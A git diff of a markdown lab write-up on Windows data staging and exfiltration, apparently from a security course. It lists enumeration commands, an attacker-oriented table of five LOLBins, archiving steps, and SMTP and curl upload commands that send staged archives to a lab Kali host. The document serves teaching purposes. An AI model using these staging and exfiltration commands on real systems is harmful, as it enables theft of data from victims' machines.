@@ -1,77 +1,3 @@
-## prerequisites 
-1. install 7zip from the website 
-2. check to make sure the other compression tools are installed doing as follows:
-tar --version
-makecab /?
-diantz /?
-Get-Command Compress-Archive
-
-## task 1
-
-I used the following script written in a .ps1 file to complete the first section:
-New-Item -ItemType Directory -Path C:\temp -Force
-
-whoami /all > C:\temp\01_user_groups_privileges.txt 2>&1
-
-tasklist > C:\temp\02_running_processes.txt 2>&1
-
-netstat -ano > C:\temp\03_network_connections.txt 2>&1
-
-sc.exe query > C:\temp\04_running_services.txt 2>&1
-
-net.exe user > C:\temp\05_local_users.txt 2>&1
-
-net.exe localgroup > C:\temp\06_local_groups.txt 2>&1
-
-net.exe localgroup Administrators > C:\temp\07_administrators.txt 2>&1
-
-ipconfig /all > C:\temp\08_network_configuration.txt 2>&1
-
-netsh advfirewall show allprofiles > C:\temp\09_firewall_policies.txt 2>&1
-
-arp -a > C:\temp\10_arp_table.txt 2>&1
-
-net.exe session > C:\temp\11_smb_sessions.txt 2>&1
-
-systeminfo > C:\temp\12_system_information.txt 2>&1 
-
-2. five other usable LOLBins
-(format later from docs)
-
-3. create a dir for your archived files 
-`New-Item -ItemType Directory -Path C:\archives -Force`
-
-then archive them to the new folder
-
-Compress-Archive -Path C:\temp\*.txt ` 
-
--DestinationPath C:\archives\enumeration-powershell.zip ` 
-
--Force
-
-<img width="391" height="49" alt="image" src="https://github.com/user-attachments/assets/207f849d-c9c0-4d36-96cb-a1b75a316032" />
-
-
-use ` Get-Item C:\archives\enumeration-powershell.zip ` to show the zipped files it should look something like the following 
-<img width="372" height="110" alt="image" src="https://github.com/user-attachments/assets/85c3d643-a81d-4efe-8c13-9bfd6c2bdec3" />
-
-
-to use tar run 
-` tar -czf C:\archives\enumeration-tar.tar.gz -C C:\temp . `
-
-to verify run
-
-` Get-Item C:\archives\enumeration-tar.tar.gz `
-
-<img width="436" height="124" alt="image" src="https://github.com/user-attachments/assets/6fdbca78-7234-4872-b3b7-7bf8aa844ee8" />
-
-
-for 7zip run
-
-`& "C:\Tools\7zip\7zr.exe" a C:\archives\enumeration-7zip.7z C:\temp\*.txt`
-
-<img width="407" height="155" alt="image" src="https://github.com/user-attachments/assets/8e9abcc1-21dd-48c5-8545-450c92daaa73" />
-
 # Data Staging and Exfiltration
 
 ## Prerequisites
@@ -111,17 +37,19 @@ net.exe session > C:\temp\11_smb_sessions.txt 2>&1
 systeminfo > C:\temp\12_system_information.txt 2>&1
 ```
 
-**Screenshot:**  
-[INSERT ENUMERATION SCRIPT/OUTPUT SCREENSHOT HERE]
-
 ---
 
 ## Additional LOLBins
 
 Five additional usable LOLBins were also identified and tested.
 
-**Screenshot:**  
-[INSERT LOLBIN SCREENSHOT HERE]
+| Command | Information Gathered | Why an Attacker Would Want It |
+|---|---|---|
+| `driverquery /v` | Lists installed drivers, including names, versions, paths, types, and status. | Helps identify outdated or vulnerable drivers and security-related software. |
+| `schtasks /query /fo LIST /v` | Displays scheduled tasks, including commands, users, triggers, and execution times. | Can reveal privileged tasks, persistence mechanisms, or possible privilege-escalation opportunities. |
+| `route print` | Shows routing tables, interfaces, gateways, and reachable networks. | Helps map the local network and identify additional reachable systems or subnets. |
+| `net.exe share` | Lists shared folders and resources hosted by the system. | Can reveal shared data, administrative shares, or useful paths to other systems. |
+| `reg.exe query "HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Run"` | Shows programs configured to launch automatically at startup or login. | Can reveal startup software, security tools, and persistence locations. |
 
 ---
 
@@ -151,11 +79,9 @@ The archive was verified with:
 Get-Item C:\archives\enumeration-powershell.zip
 ```
 
-**Screenshot:**  
-[INSERT POWERSHELL ZIP SCREENSHOT HERE]
+<img width="391" height="49" alt="image" src="https://github.com/user-attachments/assets/207f849d-c9c0-4d36-96cb-a1b75a316032" />
 
-**Verification Screenshot:**  
-[INSERT POWERSHELL ZIP VERIFICATION SCREENSHOT HERE]
+<img width="372" height="110" alt="image" src="https://github.com/user-attachments/assets/85c3d643-a81d-4efe-8c13-9bfd6c2bdec3" />
 
 ---
 
@@ -174,8 +100,7 @@ Get-Item C:\archives\enumeration-tar.tar.gz
 ```
 
 **Screenshot:**  
-[INSERT TAR.GZ VERIFICATION SCREENSHOT HERE]
-
+<img width="436" height="124" alt="image" src="https://github.com/user-attachments/assets/6fdbca78-7234-4872-b3b7-7bf8aa844ee8" />
 ---
 
 ## 7-Zip
@@ -187,7 +112,7 @@ The files were compressed using 7-Zip.
 ```
 
 **Screenshot:**  
-[INSERT 7-ZIP SCREENSHOT HERE]
+<img width="407" height="155" alt="image" src="https://github.com/user-attachments/assets/8e9abcc1-21dd-48c5-8545-450c92daaa73" />
 
 ---
 
@@ -409,7 +334,7 @@ sudo python3 -m aiosmtpd -n -l 0.0.0.0:25 > /tmp/smtp_capture.txt
 Use PowerShell to send the collected archives as email attachments:
 
 ```powershell
-Send-MailMessage -From "champuser@lab.local" -To "kali@lab.local" -Subject "Exfiltrated Archives" -Body "All files attached" -Attachments "C:\temp\enum_stage1.7z","C:\temp\enum_stage2.tar.gz","C:\temp\enum_stage3.zip","C:\temp\enum_stage4.cab" -SmtpServer 10.0.17.37 -Port 25
+Send-MailMessage -From "champuser@lab.local" -To "kali@lab.local" -Subject "Exfiltrated Archives" -Body "All files attached" -Attachments "C:\temp\enum_stage1.7z","C:\temp\enum_stage2.tar.gz","C:\temp\enum_stage3.zip","C:\temp\enum_stage4.cab" -SmtpServer 10.0.17.44 -Port 25
 ```
 
 **Screenshot Placeholder:** PowerShell command sending the attached archives
@@ -509,10 +434,10 @@ uploadserver 8080
 Use `curl.exe` to send each archive to the Kali server using HTTP POST requests:
 
 ```powershell
-curl.exe -X POST http://10.0.17.37:8080/upload -F "files=@C:\temp\enum_stage1.7z"
-curl.exe -X POST http://10.0.17.37:8080/upload -F "files=@C:\temp\enum_stage2.tar.gz"
-curl.exe -X POST http://10.0.17.37:8080/upload -F "files=@C:\temp\enum_stage3.zip"
-curl.exe -X POST http://10.0.17.37:8080/upload -F "files=@C:\temp\enum_stage4.cab"
+curl.exe -X POST http://10.0.17.44:8080/upload -F "files=@C:\temp\enum_stage1.7z"
+curl.exe -X POST http://10.0.17.44:8080/upload -F "files=@C:\temp\enum_stage2.tar.gz"
+curl.exe -X POST http://10.0.17.44:8080/upload -F "files=@C:\temp\enum_stage3.zip"
+curl.exe -X POST http://10.0.17.44:8080/upload -F "files=@C:\temp\enum_stage4.cab"
 ```
 
 
@@ -522,11 +447,14 @@ curl.exe -X POST http://10.0.17.37:8080/upload -F "files=@C:\temp\enum_stage4.ca
 
 After the transfers completed, the files were verified on the Kali system to confirm that all four archives were successfully received.
 
-![HTTP Upload Verification](https://private-user-images.githubusercontent.com/179942443/656218465-e6e374f9-0c59-4fe5-bdf9-29dd5e346546.png?jwt=eyJ0eXAiOiJKV1QiLCJhbGciOiJIUzI1NiJ9.eyJpc3MiOiJnaXRodWIuY29tIiwiYXVkIjoicmF3LmdpdGh1YnVzZXJjb250ZW50LmNvbSIsImtleSI6ImtleTUiLCJleHAiOjE3OTAxMzI0MDAsIm5iZiI6MTc5MDEzMjEwMCwicGF0aCI6Ii8xNzk5NDI0NDMvNjU2MjE4NDY1LWU2ZTM3NGY5LTBjNTktNGZlNS1iZGY5LTI5ZGQ1ZTM0NjU0Ni5wbmc_WC1BbXotQWxnb3JpdGhtPUFXUzQtSE1BQy1TSEEyNTYmWC1BbXotQ3JlZGVudGlhbD1BS0lBVkNPRFlMU0E1M1BRSzRaQSUyRjIwMjYwOTIzJTJGdXMtZWFzdC0xJTJGczMlMkZhd3M0X3JlcXVlc3QmWC1BbXotRGF0ZT0yMDI2MDkyM1QwMjU1MDBaJlgtQW16LUV4cGlyZXM9MzAwJlgtQW16LVNpZ25hdHVyZT1jMGE5OGRlMjY1NmUxMTYyNGY5NDIwNjIyMjA0ODAyN2VkOGQwNjhkMDFmZjJhZTMzMDA4MDI0OWM4NGMzNzhiJlgtQW16LVNpZ25lZEhlYWRlcnM9aG9zdCZyZXNwb25zZS1jb250ZW50LXR5cGU9aW1hZ2UlMkZwbmcifQ.b60yqlSweDBZk5RggSPi53qfghcK_5WX9o3h8HhuEEs)
+<img width="572" height="107" alt="image" src="https://github.com/user-attachments/assets/e6a50420-332a-4081-80b9-de2f32d2c962" />
 
-[HTTP Video Demo](https://drive.google.com/file/d/18fs3wFB6l-OYU7fgOvt8_O5G5aHB3fFx/view?usp=sharing)
 
 ---
+
+https://github.com/user-attachments/assets/1854952a-4caa-43a8-b300-bb391ec3b8f9
+
+
 
 ## Reflection
 
